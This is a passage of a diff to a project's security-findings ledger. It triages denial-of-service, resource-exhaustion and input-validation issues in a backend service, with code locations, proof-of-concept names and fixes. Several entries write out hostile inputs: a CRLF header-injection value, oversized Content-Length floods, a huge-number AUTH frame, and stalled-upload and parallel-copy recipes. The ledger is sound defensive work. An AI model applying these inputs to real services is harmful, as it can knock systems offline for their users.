cap lifted, 2026-12-07, the highest of 93 windows of 10 seconds). The cap now follows the pool: a write is taken while its writes and the streams in use are fewer than the pool less a reserve (a fifth, at least 4: 24 of 30, 32 of 40, 48 of 60), one source for the pool and the cap (`eds.db.pool.size` from `EDS_DB_POOL_SIZE`, `PoolSize`), the Member's 4 unchanged. The row stays Partly, and this part is closed only after the gate passes: the 15 minute run with 16 users and a pool matched to the load (40), 0 FAILED, and the realistic profile with the default pool and 0 refusals (`RUNNING.md`, "The two load profiles"). Done: a count of the writes by Member (4) and stone (the budget of the pool), a lock timeout for the rows (`EDS_DB_LOCK_TIMEOUT`, 3 s, 30 s at the end of an upload), `SERVICE_BUSY` on the REST path and for a WebSocket frame, a large copy or move holds two places. R2-HTTP-1 (the stone-wide stop by slow uploads) is closed by it, for what it described: nothing which can meet a row an upload holds waits for it without a bound and without a limit on how many wait. Writes are counted (4 a Member, the budget of the pool for the stone, two connections for a large copy) and timed; the fetch of inline content and the mark of damaged content after a download save the sanity status only if the row is free (`FOR UPDATE SKIP LOCKED`: skipped for any held row and written again at the next fetch, the answer of that fetch unaffected), so no read waits for a row (test: 40 concurrent fetches against a held row all answer; a damaged object gets its status when the row is free); login and logout are timed (3 s) and limited by the passphrase places; the writes and the streams in use together stay under the budget of the pool (24 of 30), and a write which finds the room taken is answered 503. What is not limited, by reason: the work of the Stone Administrator on the stone (settings, status, MasterKey, schema), the background work (sanity, rotations; one each at a time) and the removal of an expired session at its first use. A login can still be answered 503 now and then by a Member who keeps the Member row of another busy with a trickled upload and `addTrustee` (bounded by the lock timeout; written in `SECURITY.md`). Left for the Medium round: R8-HTTP-5 (the stalled upload), R6-DATA-6 (the pool budget), the numbers 4 and 3 s as settings, and the token taken inside the transaction (a counted write takes its place at the entry, so the wait is bounded by the lock timeout and not by the place)
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: temporary denial of service by one Member or by accident with a few clients (a slow phone upload of a replaced file while another client copies or moves the object), no data loss; a lock timeout alone closes the first class; joins the topic 'Simple source-independent limits' (proposal of 2026-12-03; the owner may overrule)
-- Where: DataDao.java:157-180 (`lockContentWithThumbnails`, FOR UPDATE without timeout), :143 (`lockData`), CommonDao.java:248 (`lockMetadata`); UploadDataManager.java:134-140 (locks taken before the body is read); no `lock_timeout` anywhere; pool of 30 (`EDS_DB_POOL_SIZE`), acquisition 5 s; ProcessDataManager.java:314-376 (copy and move take two write places and no place of StreamLimit); ContentCopier.java (Reader.start opens a second connection); StandardSetting STREAM_MAX_DOWNLOADS (16) covers downloads and uploads only
-- Reproduction: PoC data/tL.py: one upload at 40 KB/s to object X plus 34 copyData of X by the same Member: 27 sessions waiting for a lock, 41 connections; a login answered 594 after 5.0 s three times, GET /status 500, 7 copies 500, the rest finished after the upload ended. PoC data/tP.py: 40 parallel copies of an 11 MiB object: 27 x 200, 12 x 500, 1 x 594 ("Unable to acquire JDBC Connection"), a probe of /status took 4.6 s. Data stayed consistent.
-- To close it: Nothing more for 2.0: the stalled upload and the pool budget are accepted (owner, 2026-12-07). If it is taken up again: time the body of an upload on the receiving side and answer 408 (R8-HTTP-5); count the fixed connections of the peers and the rotation workers in the pool budget (R6-DATA-6); make the numbers settings if the owner wants them.
-- Re-found in round 6 (R6-DATA-6): the pool budget: the fixed connections (peer listener and sender, up to 4 claims) are not in the default arithmetic of 30 minus 16 (application.properties :42-45); copies take two connections; whether the rotation workers take two each and no place: not checked (RotationBean)
-- Re-found in round 8 (R8-HTTP-5; PoC `http/stall1.py`, `poc_workers.py`): `PUT /data/{id}/content` with `Content-Length: 10000000`, 100 bytes sent, then silence: no answer, the connection ends at 60.1 s with an EOF (not an EDS answer) although `eds.stream.write.timeout.seconds` was 5: `PacedInput.counted` checks the floor only after `super.read` returned, so a read which waits is not interrupted. The upload holds its worker, DB connection and the row locks (`lockContentWithThumbnails`) meanwhile; 16 stalled uploads of three Members pin all sixteen places of the stone; on H2 (2 CPU, 512 MB) the stone stayed responsive (the pool is larger than 16). With `eds.stream.min.bytes.per.second=0` only the read timeout applies per read (a byte per 59 s keeps the upload to the 3600 s transaction timeout; the repeated trickle is SUSPECTED). Fix named: time the body on the receiving side (a timer, as `BodyReceiver` does) or a shorter read timeout for uploads, and answer 408 before closing; with the lock timeout of the row.
-
-### R5-FEAT-6 / R6-FEAT-6: Signal frames have no frame-rate limit: an empty signal is free, and each signal is authenticated against the database before the interval is looked at
-
-- Severity: Low; CONFIRMED; long-standing
-- Status: Open. round 5, features reviewer
-- Scope: Backend
-- Relevance: Accept: needs a hostile Member who has joined a Circle; a cheap fix if wanted (spend one unit of a frame budget before the database check, a signal costs at least 1); joins R5-HTTP-11 (proposal of 2026-12-03; the owner may overrule)
+- Severity: Low
+- Status: Open
+- Relevance: Accept
 - Where: SocketHub.signal (~1087-1105) and Budget (`signals.take(signal.length())`, take(0) always passes); features.signal -> FeatureManager.signal (verifyRequest and a Trustee read for every frame)
 - Reproduction: PoC features/ws/Ws.java flood: 3000 empty SIGNAL frames to `calls` in 0.13 s were all handled and delivered (roughly 600 to 1000 a second for one connection, each with a database read).
 - To close it: Spend one unit of a frame budget (like ENTRY_BURST) before the database check, and let a signal cost at least 1 even when empty.
-- Re-found in round 6 (R6-FEAT-6): the same, three parts: no per-Member or per-period limit on REST writes, free empty signals, and the budget; see also R5-HTTP-11 and RUNE4-7 (Accepted)
-- Re-found in round 8 (FEATURES-13 item 5, see R8-FEAT-13): the `signal` check (`FeatureManager.signal`) runs a full authentication and three queries before `due()` drops a signal which comes too soon, so a Member's frames cost a database round each at connection speed even when dropped (`SocketHub.signal` :1033-1055).
 
-### R5-FEAT-8: Data Type values are not checked as media types
+#### R6-FEAT-7: Edits, closes and removals of entries are invisible to a client which was offline: no new position, no "changed after"
 
-- Severity: Info; CONFIRMED; long-standing
-- Status: Accepted (a Data Type value is not checked as a media type: it is a label the Member chooses, nothing reads it as one; checked 2026-12-04)
-- Scope: Backend
-- Relevance: Accept: limit; no reader of the value needs a media type
-- Where: ProcessDataTypeManager.doProcess (`type = request.getType().trim()`), ProcessDataTypeRequest validation (only empty or over 255 characters is refused)
-- Reproduction: PoC features/: `PUT /dataTypes/{name}` with `text/plain\r\nX-Evil: 1`, `not a type` and `text/\x00html` are stored.
-- To close it: Check `type/subtype` token characters at the boundary.
-
-### R5-BBOX-10 / R8-DATA-5: The log lines of a lost name race carry names and the full SQL
-
-- Severity: Info; CONFIRMED; long-standing
-- Status: Accepted (documented: 9981f470; Hibernate's warning stays: it is the only trace of the cause of a real database failure, the knob to silence it is documented)
-- Scope: Backend
-- Relevance: Accept: documented; owner question open, the default stands
-- Where: Hibernate logger `org.hibernate.orm.jdbc.error` at WARN for expected unique violations (12 parallel addData with one name, 8 parallel createCircle): per conflict two lines with the insert statement and its values; on PostgreSQL the DETAIL `Key (...)=(...)` too
-- Reproduction: PoC blackbox/ stone.log of the H2 run.
-- To close it: `quarkus.log.category."org.hibernate.orm.jdbc.error".level=ERROR` (or filter SQLState 23505), as the conflicts are answered correctly.
-- Re-found in round 8 (R8-DATA-5; PoC `data/stress.py 20`): 10 threads for 20 s, mostly lost name races, wrote about 15,800 log lines, three WARN lines per lost race (HHH000247 and the SQL state); the answers are right (404 or 409 with a text, never 500). Fix named: raise `org.hibernate.orm.jdbc.error` to ERROR in `application.properties`.
-
-### R5-BBOX-13 / R8-BBOX-10: The scripts eds.sh and `stone` build JSON by string concatenation: an account name with a quote or backslash breaks the request
-
-- Severity: Info; SUSPECTED (not run)
-- Status: Open. round 5, blackbox reviewer
-- Scope: Ops
-- Relevance: Accept: the operator's own input; tooling only (proposal of 2026-12-03; the owner may overrule)
-- Where: eds.sh ~1260 (`printf '{"accountName":"%s",...}' "${adminAccount}"`), `stone` (the same style for masterkey load); the claim code is checked for a quote or backslash, the account name apparently not
-- Reproduction: Read only.
-- To close it: Check the name against the name rule or build the JSON with jq or python.
-- Re-found in round 8 (R8-BBOX-10; SUSPECTED, by reading `loadMasterKey` and `rotateMasterKey` in `stone` and `eds.sh`): only `"` and `\` are refused; a tab, a newline or another control character in the typed account name gives invalid JSON (an error message, no leak). `eds.sh masterkey load` talks plain `http://localhost:${PORT}` with no pin; against a stone with a certificate it fails closed (426). Fix named: refuse control characters too, or build the body with `jq`.
-
-### DOC5-6: A name or label which exists already is answered IDENTIFICATION_WARNING (404): status keys, entries, Circles and Data Objects, while an account name gets CONSTRAINT_ERROR
-
-- Severity: Info; CONFIRMED (read)
-- Status: Accepted (documented: 9981f470; a code change would turn 404 into 595, a contract change after the model freeze)
-- Scope: Backend
-- Relevance: Accept: documented; owner question open, the default stands
-- Where: managers/StatusManager.createKey:177 ("A status key with the label '...' exists already"), FeatureManager.java:843 (entry name in use, R5-FEAT-9 (b)), ProcessCircleManager.java:302, ProcessDataManager.java:522: IDENTIFICATION_WARNING, which is the answer for "not found"; ProcessMemberManager.java:277, 689: CONSTRAINT_ERROR for an account name
-- Reproduction: Read the files.
-- To close it: One return code for "the name is taken" (CONSTRAINT_ERROR) in the contract and the code, or one sentence in the contract which says that IDENTIFICATION_WARNING means taken for names; a client change if the code changes.
-
-### R6-AUTHZ-13: An expired invitation which is not yet swept blocks createMember and a rename to its name with "already exists"
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: documented in members.md; a fix needs a delete and a lock in two more places, and the block lasts at most until the hourly sweep)
-- Scope: Backend
-- Relevance: Accept: documented (df437d17); the block ends with the hourly sweep
-- Where: ProcessMemberManager.createMember :208 and updateOwnAccountName :711 (`findMemberByName != null`, no exception for an expired invitation) against inviteMember :271-272 (has it); the sweep is SanityManager.clearExpired, hourly (and wrong east of UTC, R5-FEAT-1)
-- Reproduction: Would be confirmed by: invite "x", wait for the expiry, `createMember` "x" before the next sanity run: ACCOUNT_EXISTS; `inviteMember` "x" works. Not run.
-- To close it: Treat an expired invitation as free in all three places, or delete it at the check.
-
-### R6-HTTP-7 / R8-FEAT-11: Responses with inline content and pages of entries are built whole in memory with no response budget, and the body budget counts its own bodies once while holding them twice
-
-- Severity: Low; SUSPECTED (read-only review, not run); regression of 996f91e0
-- Status: Accepted (small groups: needs many concurrent large reads, a hostile Member or a very large Circle; temporary; the exposure is not larger than before). round 6 (read-only review, not run); regression of 996f91e0
-- Regression of 996f91e0 (47019591 touched it): the request side only: `BodyReceiver` (Buffer plus the `getBytes()` copy in `Pending.arrived` :290-298, the budget given back at arrival before the request is handled) is new code of 996f91e0; the exposure is no larger than at bc13ac3b^, where bodies were unbudgeted, so the owner decides whether it counts; the response side (FetchDataManager, MAX_ENTRY_PAGE 200, SocketHub 32 M queue, the inline default 10485760) is identical at bc13ac3b^ and independent
-- Scope: Backend
-- Relevance: Accept: any Member can do it only by many parallel large reads; temporary (proposal of 2026-12-03; the owner may overrule)
-- Where: FetchDataManager.readSmallDataObject :199-229 (decrypted byte[], then Base64 in the JSON); FeatureManager.entries with Constants.MAX_ENTRY_PAGE 200 and a 70000-byte kind; SocketHub MAX_PENDING_SENT 32 M characters (:135, :1425); ContentCopier.copyInMemory; BodyReceiver.Pending.arrived :290-298
-- Reproduction: Would be confirmed by: store a 10 MiB inline object (the default maximum), start 30 `GET /api/v1/data/{id}` at once against a stone with `-Xmx256m`; add 200 chat messages of 70000 bytes and LIST 200 on 20 connections: expect OutOfMemoryError or long GC pauses, and for the second case a connection closed with 1013 "too much waiting". Not run.
-- To close it: Stop a page of entries at about 4 MiB, count inline responses against a budget (or lower the inline default), release the Buffer earlier.
-- Re-found in round 8 (R8-FEAT-11, SUSPECTED; not run): a listing has no bound on the size of a response: `Constants.MAX_ENTRY_PAGE` is 200 and `kind.size` may be up to `eds.data.max.inline.size` (10 MiB); each entry is decrypted and Base64-encoded in memory (`convert`). A Stone Administrator who installs a kind with a large `size` lets a Member store 200 such entries and list them in one request (about 2.7 GB of Base64 heap); the largest shipped `size` is 70000 (a page of about 19 MB). Fix named: cap the sum of the content of a page, or cap `kind.size` below the inline size.
-
-### REV-N3: One Trustee whose stored public key can not be read aborts the whole Circle Secret rotation
-
-- Severity: Low; SUSPECTED (REVIEW.md N-3, read from the code; not run); long-standing
-- Status: Accepted (owner, 2026-12-07). REVIEW.md (external review of 2026-12-05). The design review of 2026-12-07 confirmed that no path reaches it: `MemberEntity.publicKey` is `nullable = false`, the only non-key value stored is the invitation marker, which `fromArmored` already refuses as a `CryptoException`, and an invited account has no Trustee row; a garbage key gives a `CryptoException` without the names. The rotation `end` step is logged at DEBUG only, so naming the Trustee there would not show without one more change. Nothing is changed; a Trustee is never skipped.
-- Scope: Backend
-- Relevance: Accept: no reachable path today (the public key of a Member is made by the stone and row-sealed); it becomes a standing availability fault only if the row seal is broken (R5-CRYPTO-1)
-- Where: RotationManager.java :157-172 (`wrapCircleKey(trustee.getMember(), circle, next, secret)` inside the loop over all Trustees); MemberKeyPair.fromArmored (null not covered by its catch)
-- Reproduction: Would be confirmed by: store an unreadable public key for one Member of a Circle and rotate its Circle Secret: the whole rotation fails and nobody is told which Trustee. Not run.
-- To close it: Name the Trustee in the refusal and log it; whether to skip that Trustee (it would lose access) is an owner decision.
-
-### REV-N4: The limits by source fall back to "no source" when there is no active request context
-
-- Severity: Info; read from the code (REVIEW.md N-4)
-- Status: Accepted (small groups: nothing in the code asks for a source outside a request; a future async consumer would have to pass it on)
-- Scope: Backend
-- Relevance: Accept
-- Where: SourceFilter.current() :108-115
-- To close it: Pass the source explicitly to any future asynchronous caller.
-
-### REV3-10: `@SuppressWarnings` remains in the code, against the rule of none
-
-- Severity: Low; found by the DATA-5 implementer and review
-- Status: Partly (2026-12-08, inc26, owner: reduced, with a ratchet). Before: Open (own tidy-up ticket later, owner 2026-12-07). The premise that the suppressions hide nothing was false: the Sonar scan runs PMD, FindBugs with findsecbugs and sb-contrib, and a `SuppressWarningFilter` hides the findings of the keys an annotation names (the findsecbugs ones are CRITICAL), so only the annotations whose key no Sonar tool reports were inert. Done: 116 annotation lines (the implementer counted 117; recounted in the source) and 2 `//noinspection` comments before, 80 annotation lines after (25 main, 55 test; 85 keys over 59 lines of the allowed file): 14 inert annotations deleted (5 main, 9 test) and 2 inert comments, 23 annotation lines removed by changing the code so that the tool is quiet (`final int connected`, a `@Nullable`, a record in `DownloadDataManager`, `SplittableRandom` for the test data, `DigestInputStream` instead of a digest field in the test streams, ...). `NoSuppressionsTest` (9 tests) compares the annotations found in the sources with `allowed-suppressions.txt` (rule, file, count, reason): a new one, a stale entry and a changed count fail it, and it pins the Sonar exclusions of the poms. Left, each with its reason in that file: `java:S3437` x16 and `java:S4926` in eds-api (needs the decision whether those classes stay Serializable), `java:S2925` x8 in the tests (Awaitility, not in the local repository), `SQL_INJECTION_JDBC` and `S2077` in `EncryptedDataStore`, `SQL_INJECTION_JDBC` and `S6912` in `SchemaManager`, `URLCONNECTION_SSRF_FD` and `S1166` (`awaitFetch`) in `MasterKey`, and the 55 annotation lines of the tests
-- Confirmed (2026-12-09, gate E): the Sonar scan of the change reported 0 new violations in the files of inc26 (the only two findings of that scan were in the test of inc25 and were fixed); the PMD, FindBugs and fb-contrib rules which the removed markers hid did not fire on the changed sites.
-- Scope: Backend
-- Relevance: Fix if cheap: an owner rule, no effect on behaviour; each needs an honest fix or a written reason
-- Where: `eds-core/src/test/resources/allowed-suppressions.txt` (the list), `NoSuppressionsTest`; main: eds-api (`java:S3437` x16, `java:S4926`), EncryptedDataStore, SchemaManager.java, MasterKey.java (`awaitFetch`, `URLCONNECTION_SSRF_FD`), HybridKem, ProcessTrusteeManager, UploadDataManager, BodyCounter
-- To close it: the decision on the Serializable classes of eds-api (16 + 1), a way to write the 8 waits of the tests without `java:S2925`; a suppression is added only with the owner's approval and written in `allowed-suppressions.txt` (the line for ITERATIONS.md is still to be written).
-
-### REV4-1: What the metadata seal does not cover (found by the TOPIC8-1 review)
-
-- Severity: Low; reading and the PostgreSQL lock test
-- Status: Accepted (decided 2026-12-05: names and media type unsealed, no `eds_datatypes` seal)
-- Scope: Backend
-- Relevance: Accept: a database writer who changes these gains no authority; the ids 1 to 4 are checked by name when a type is loaded
-- Where: DataTypeEntity.java (`@PostLoad`), MetadataEntity.java
-- To close it: Only if the owner wants a seal on `eds_datatypes`; add the PostgreSQL case (insert under a metadata row while the rotation job holds its batch must not wait) when the lock tests are next touched.
-
-### R4-1: The limits of an invitation chain can be exceeded for a moment when the root account of the chain is deleted
-
-- Severity: Low; found by the review of Wave 1 (REVIEW.md 9.3, R4-1), read from the code, not reproduced; the Javadoc of the method admits the fallback
-- Status: Accepted (owner, 2026-12-07): needs a deleted chain root and two simultaneous invitations; the limits are soft protection. Before: Open
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: the limits (20 pending, 10 an hour) stop being exact for one moment, nothing is lost or leaked; it needs two members of a chain whose root account is gone
-- Where: ProcessMemberManager.java :344-349 (the fallback to the requester's row), :355-373; CommonDao.java :448-456
-- To close it: Count under one lock for the whole chain (re-root the chain when its root is deleted), or count under the requester's own row and accept the limit per member; or write the transient excess down as accepted.
-
-### R4-3: The start does not check the width of the id columns of a version 4 database
-
-- Severity: Low; found by the review of Wave 1 (REVIEW.md 9.3, R4-3), read from the code
+- Severity: Low
 - Status: Open
-- Scope: Backend
-- Relevance: Owner decision: recommendation: accept and keep it written. 2.0 is a clean break (databases from before 2.0 are made anew, RUNNING.md), the failure is visible (an error on the first id above 2^31) and nothing is corrupted; neither the code nor the ledger recorded it until now
-- Where: SchemaMigrations.java :52 (a found version equal to the current one is accepted); SchemaManager.java :278-281
-- To close it: Accept; or inspect the id column types at the start and refuse a database whose ids are INTEGER (a few lines, H2 and PostgreSQL catalog queries).
-
-### R4-4: Mixed restart of stones from before and after DATA-5 can run the same claim twice
-
-- Severity: Low; found by the review of Wave 1 (REVIEW.md 9.3, R4-4), read from the lock semantics, not reproduced
-- Status: Open
-- Scope: Backend
-- Relevance: Owner decision: recommendation: accept, not applicable to 2.0: there is no upgrade from pre-2.0 stones (clean break), so a stone of the old form never shares a database with one of the new form; duplicated work only, nothing corrupted
-- Where: PostgresClaims.java (`pg_try_advisory_lock(?, ?)` with `objsubid = 2` replaced by `pg_try_advisory_lock(?)` with `objsubid = 1` in 89f1862a)
-- To close it: Accept; or write it into the release notes for any later change of the lock form.
-
-### R6-HTTP-11: The status and the log are blind to the refusals of the first HTTP layer (413, 408, 503, the redirect and 426), and short-lived under a flood
-
-- Severity: Info; SUSPECTED (read-only review, not run); regression of 703ce1c1, 996f91e0
-- Status: Accepted (small groups: observability only). round 6 (read-only review, not run); regression of 703ce1c1, 996f91e0
-- Regression of 703ce1c1, 996f91e0: reach widened: BodyLimit refused before `StatusFilter` already at bc13ac3b^, but 703ce1c1 added `SecureTransport` (redirect / 426) and 996f91e0 `BodyReceiver` (408 / 413 / 503), both answering before JAX-RS without being counted; plain HTTP was simply served and counted at bc13ac3b^
-- Scope: Backend
-- Relevance: Accept: observability only, nothing is lost or leaked (proposal of 2026-12-03; the owner may overrule)
-- Where: BodyLimit.refuse, BodyReceiver, SecureTransport.check (Vert.x filters) against StatusFilter (JAX-RS, counts only what reaches it); CommonService.runRequest logs INFO per request (:174); log rotation 10M x 5 (accessories/podman/stone :1333-1336, eds.sh :860-863)
-- Reproduction: Would be confirmed by: 1000 requests with `Content-Length: 99999999999` (answered 413) and a plain HTTP request to a stone with a certificate, then `GET /status`: the request and failure counts do not show them. Not run.
-- To close it: Count the refusals in `StatusCollector`.
-
-### R6-HTTP-14: The TLS certificate is read at the start only, and a vanished WebSocket client stays present for five minutes
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: operations; the deployment (TLS in the stone or at a proxy) is undecided). round 6 (read-only review, not run)
-- Scope: Ops
-- Relevance: Accept: the recommended deployment ends TLS at a proxy, so the certificate part matters only with `EDS_TLS_CERT`; the deployment is not decided (proposal of 2026-12-03; the owner may overrule)
-- Where: application.properties :67-69 (`quarkus.http.ssl.certificate.files`, no `certificate.reload-period`), `quarkus.http.idle-timeout=5M`; SocketEndpoint (no ping / pong)
-- Reproduction: Would be confirmed by: replace the certificate files of a running stone and check the served certificate; pull the network cable of a client with a joined Circle and watch `presence` for 5 minutes. Not run.
-- To close it: `quarkus.http.ssl.certificate.reload-period`; a WebSocket ping.
-
-### R6-HTTP-15: The first WebSocket frame is parsed in full, with numbers of any length, before the AUTH is looked at
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: the cost is probably small (not measured); a single frame is capped at 256 KiB and decoded in full before the hub counts it). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: not worth a fix unless measured (proposal of 2026-12-03; the owner may overrule)
-- Where: SocketCodec.parse :55-89 (every field, `longValueExact`); SocketHub.handleFirst :671-685; MAX_PENDING_RECEIVED_BEFORE_AUTH 64 KiB (:152; a single frame up to 256 KiB is decoded before it counts)
-- Reproduction: Would be confirmed by: connect and send `{"type":"AUTH","after":<60000 digits>}` in a loop from 8 connections and measure the CPU of the stone. Triage: PARTLY, cost of a 60,000-digit number probably a few ms, not "quadratic tens of ms". Not run.
-- To close it: Nothing unless a measurement shows more; else read the AUTH fields first.
-
-### R6-DATA-8: The listening connection goes back to the pool still LISTENing when the loop ends with an exception
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: negligible: only a RuntimeException in the listener leaves a live connection LISTENing (an SQLException normally means a dead connection, which Agroal drops)). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: negligible (proposal of 2026-12-03; the owner may overrule)
-- Where: peers/PostgresPeers.java :177-203 (`listen`: try-with-resources on `source.open()`, no UNLISTEN; `close()` :165); DatabaseProducer.connectionSource :112-115 (pooled Agroal connections)
-- Reproduction: Would be confirmed by: force `peers.connect(...)` or `received` to throw a RuntimeException in the listener on PostgreSQL, then look at `pg_listening_channels()` on a pooled session later used by a request. Not run.
-- To close it: `UNLISTEN *` before the close, or `abort()` the connection.
-
-### R6-DATA-9: A lookup of a Data Object by bare `dataName` takes the newest object of that name over all Circles of the Member
-
-- Severity: Low; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (documented: 82078a19; a bare dataName takes the newest metadata row of that name over the Member's Circles, and with a circleId the answer is 403 if it is in another Circle)
-- Scope: Backend
-- Relevance: Accept: documented limit; the Member names objects in their own Circles
-- Where: MetadataEntity.java :50-57 (`metadata.findByMemberAndName`, `order by m.id desc`, no Circle or folder condition); DataDao.java :291; FetchDataManager.java :137
-- Reproduction: Would be confirmed by: two Circles with an object `report.pdf`, `FetchDataRequest` with `dataName` and no Circle or folder: the newest by id wins. Membership is checked, so nothing leaks. Not run.
-- To close it: Require `circleId` (and the folder) with the name, or answer an ambiguous name with a warning.
-
-### R6-DATA-10: All writes which add stored bytes serialise on the one `eds_versions` row
-
-- Severity: Info; SUSPECTED (read-only review, not run); regression of 00ae132a
-- Status: Accepted (small groups: the intended design of 00ae132a, a cost not a defect; the load test numbers decide). round 6 (read-only review, not run); regression of 00ae132a
-- Regression of 00ae132a: the cost of the intended design: `lockStoredBytes` and `StorageCeiling.confirm` do not exist at bc13ac3b^ (only the unlocked `check`); 00ae132a added the row lock to close R2-DATA-5, as the last lock of the transaction; listed as a regression because it is a new serialisation point, the owner decides whether it counts
-- Scope: Backend
-- Relevance: Accept: not a flaw (proposal of 2026-12-03; the owner may overrule)
-- Where: CommonDao.lockStoredBytes :713, lockForTheFirstAccount (both `select ... from VersionEntity` FOR UPDATE); StorageCeiling.confirm :94
-- Reproduction: Confirm with the load test numbers for chat writes (the 30 minute test of cffe3959 ran 14,221,035 requests with 0 failed and 0 deadlocks). Not run for this finding.
-- To close it: Nothing, unless the load test shows a limit; then a counter per stone instead of a row lock.
-
-### R6-DATA-12: The sanity job is exclusive only where a Claims source is installed (PostgreSQL)
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: H2 is the test system; the reviewer says itself it is no problem). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: a note (proposal of 2026-12-03; the owner may overrule)
-- Where: SanitizerSchedule.runSanitizing (`Claims.tryClaim(Claims.SANITY, 0)`); PeerStartup.java :80 (Claims installed only for PostgreSQL)
-- Reproduction: Read the files; two H2 stones cannot share a database anyway. Not run.
-- To close it: Nothing.
-
-### R6-DATA-13: Two small windows: a rotation between the Trustee read and the content read of an inline fetch, and a status key in `validKeys` after a withdraw
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: negligible: the first window is under the 5 s grace of the retiring secret, the second is cleared by the peers message and on a gap). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: a note (proposal of 2026-12-03; the owner may overrule)
-- Where: FetchDataManager.readSmallDataObject :199-232 (content in one statement; RotationBean.GRACE_MILLIS = 5000); StatusBean (`KEY_WITHDRAWN` handler :111; unknown tokens fall through to the Session check)
-- Reproduction: Cannot tell by reading (a); (b) negligible. Not run.
-- To close it: Nothing.
-
-### R6-FEAT-5 / R8-FEAT-6: The depth cap of 16 leaves orphans and weakens the closed check, and `about_id` has no foreign key
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (the chain is bounded: db3c8760, 9c1b7aac; the foreign key on about_id is a schema change after the freeze and stays a documented limit, 82078a19; owner question open, the default stands)
-- Scope: Backend
-- Relevance: Accept: the chain is closed; the foreign key is a limit
-- Where: FeatureManager.java :99 (MAX_DEPTH), :774 (`refuseClosed` stops at 16), :883 (`remove` stops at 16); eds-schema.sql :684 (`about_id INTEGER`, no foreign key)
-- Reproduction: Would be confirmed by: a declaration with 17 or more chained kinds (32 allowed) and entries that deep, remove the first: the deepest entries stay with a dangling `about_id`. The reviewer's chain of 18 with a self kind cannot be built (a kind with `about` needs one for its first entry, R5-FEAT-5 (b)); his claim that `closeEntry` checks only the direct parent is not real (:556-559 walks the chain). Not run.
-- To close it: Reject a declaration whose `about` chain is longer than 16, together with the cycle check of R5-FEAT-5.
-- Re-found in round 8 (R8-FEAT-6; PoC `features/t4.py`): the Stone Administrator replaces the declaration back and forth (kind `b` about `a`, then `a` about `b`), each version valid, and Members add entries in between: 25 entries; `DELETE` of the root removes 17, 8 remain, and the highest remaining one has `about: null`; the orphans are listed and `refuseClosed` no longer reaches an ancestor. Not a regression: at the round-1 tree the kind chain was unbounded and only the entries were walked to 16; db3c8760 and 9c1b7aac bound the kinds, not the entries. Fix named: let `remove` walk the chain without a depth bound but with a visited set (entries point to older ones only, so it ends), or refuse a declaration change which lets existing entries chain beyond 16.
-
-### R6-FEAT-7: Edits, closes and removals of entries are invisible to a client which was offline: no new position, no "changed after"
-
-- Severity: Low; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Open. round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Owner decision: unread means new entries by the design of the text; a client which missed a socket event sees an edit only on a full relist (proposal of 2026-12-03; the owner may overrule)
+- Relevance: Owner decision
 - Where: FeatureManager.java :462-501 (`changeEntry` keeps the position, sets only `changed`), :548-580 (`closeEntry` sets neither), :512-534 (removal); FeatureDao.java :172-232 (only `position` filters, no `changed`, no tombstone); FEATURES.md :137-138 (count / after mean "unread")
 - Reproduction: Would be confirmed by: a client syncs `after=P`; meanwhile a message is edited, another removed and a plan closed; `list?after=P` and `count?after=P` show none of them. Not run.
 - To close it: Give a change and a close a new position (as `replace()` does), or document "relist after a gap".
 
-### R6-FEAT-10: A damaged entry content is answered as success with `content: null`
+#### R8-FEAT-5: `keep: member` and `member-about` let a Member replace their entry whatever the kind says about change and remove
 
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: needs a corrupted row (database write access or disk damage); the sanity check already reports it). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: no hurry (proposal of 2026-12-03; the owner may overrule)
-- Where: FeatureManager.java :1098-1111 (`content()` catches RuntimeException and returns null), :591-598 (the single read the same)
-- Reproduction: Would be confirmed by: corrupt one entry's data bytes in a test database and `GET` it: 200 with no content (the author may then "change" it blindly). Not run.
-- To close it: INTEGRITY_ERROR on the single read, a `damaged` flag in lists.
-
-### R6-FEAT-11: Test gaps of the feature code: no test for a concurrent prune, a removed Member, a replaced declaration with entries, a chain deeper than 16, the REST rate, ageing on PostgreSQL
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: tests only; they belong to the fixes of R5-FEAT-2, R5-FEAT-3, R5-FEAT-4, R5-FEAT-5 and R5-FEAT-6). round 6 (read-only review, not run)
-- Scope: Backend
-- Relevance: Accept: not a defect of the code (proposal of 2026-12-03; the owner may overrule)
-- Where: eds-core/src/test/java/net/haugr/eds/core/FeaturesTest.java
-- Reproduction: Read the test list; none of the cases above is covered (no test was removed since bc13ac3b^). Not run.
-- To close it: Add each test with the fix of its row.
-
-### R6-BBOX-4 / R8-BBOX-2: No supervision of the container: a crash or an OOM kill leaves the stone down until somebody notices
-
-- Severity: Low; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: operations; the owner may raise it: for a family stone with no one watching, one flag closes it). round 6 (read-only review, not run)
-- Scope: Ops
